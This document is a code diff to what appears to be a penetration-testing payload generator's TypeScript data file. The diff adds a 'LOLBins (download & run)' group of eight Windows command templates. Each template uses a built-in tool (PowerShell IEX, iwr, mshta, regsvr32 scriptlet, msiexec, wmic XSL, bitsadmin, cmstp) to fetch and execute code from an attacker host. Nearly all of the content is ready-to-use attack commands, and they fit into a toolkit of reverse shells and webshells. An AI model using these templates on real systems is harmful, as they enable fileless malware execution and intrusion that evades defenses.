@@ -1,7 +1,7 @@
 import { PayloadEntry } from "../../lib/api"
 
 export type Platform = "linux" | "windows" | "any"
-export type Group = "reverse" | "bind" | "listener" | "msfvenom" | "tty" | "web" | "transfer"
+export type Group = "reverse" | "bind" | "listener" | "msfvenom" | "tty" | "web" | "transfer" | "lolbin"
 
 export interface Payload {
   id: string
@@ -20,6 +20,7 @@ export const GROUPS: { id: Group; label: string }[] = [
   { id: "tty", label: "TTY upgrade" },
   { id: "web", label: "Webshells" },
   { id: "transfer", label: "File transfer" },
+  { id: "lolbin", label: "LOLBins (download & run)" },
 ]
 
 export const PAYLOADS: Payload[] = [
@@ -391,6 +392,62 @@ export const PAYLOADS: Payload[] = [
     label: "PowerShell download",
     platform: "windows",
     template: "powershell -c \"(New-Object Net.WebClient).DownloadFile('http://{{lhost}}:{{lport}}/FILE','FILE')\"",
+  },
+  {
+    id: "lolbin-pwsh-iex",
+    group: "lolbin",
+    label: "PowerShell IEX (fileless)",
+    platform: "windows",
+    template: "powershell -c \"IEX(New-Object Net.WebClient).DownloadString('http://{{lhost}}:{{lport}}/FILE.ps1')\"",
+  },
+  {
+    id: "lolbin-pwsh-iwr",
+    group: "lolbin",
+    label: "PowerShell download & run",
+    platform: "windows",
+    template: "powershell -c \"iwr http://{{lhost}}:{{lport}}/FILE -o C:\\Windows\\Temp\\FILE; C:\\Windows\\Temp\\FILE\"",
+  },
+  {
+    id: "lolbin-mshta",
+    group: "lolbin",
+    label: "mshta HTA",
+    platform: "windows",
+    template: "mshta http://{{lhost}}:{{lport}}/FILE.hta",
+  },
+  {
+    id: "lolbin-regsvr32",
+    group: "lolbin",
+    label: "regsvr32 scriptlet",
+    platform: "windows",
+    template: "regsvr32 /s /n /u /i:http://{{lhost}}:{{lport}}/FILE.sct scrobj.dll",
+  },
+  {
+    id: "lolbin-msiexec",
+    group: "lolbin",
+    label: "msiexec remote MSI",
+    platform: "windows",
+    template: "msiexec /q /i http://{{lhost}}:{{lport}}/FILE.msi",
+  },
+  {
+    id: "lolbin-wmic-xsl",
+    group: "lolbin",
+    label: "wmic XSL",
+    platform: "windows",
+    template: "wmic os get /format:\"http://{{lhost}}:{{lport}}/FILE.xsl\"",
+  },
+  {
+    id: "lolbin-bitsadmin",
+    group: "lolbin",
+    label: "bitsadmin download",
+    platform: "windows",
+    template: "bitsadmin /transfer j /download /priority foreground http://{{lhost}}:{{lport}}/FILE C:\\Windows\\Temp\\FILE",
+  },
+  {
+    id: "lolbin-cmstp",
+    group: "lolbin",
+    label: "cmstp INF",
+    platform: "windows",
+    template: "cmstp /ni /s http://{{lhost}}:{{lport}}/FILE.inf",
   },
 ]
 
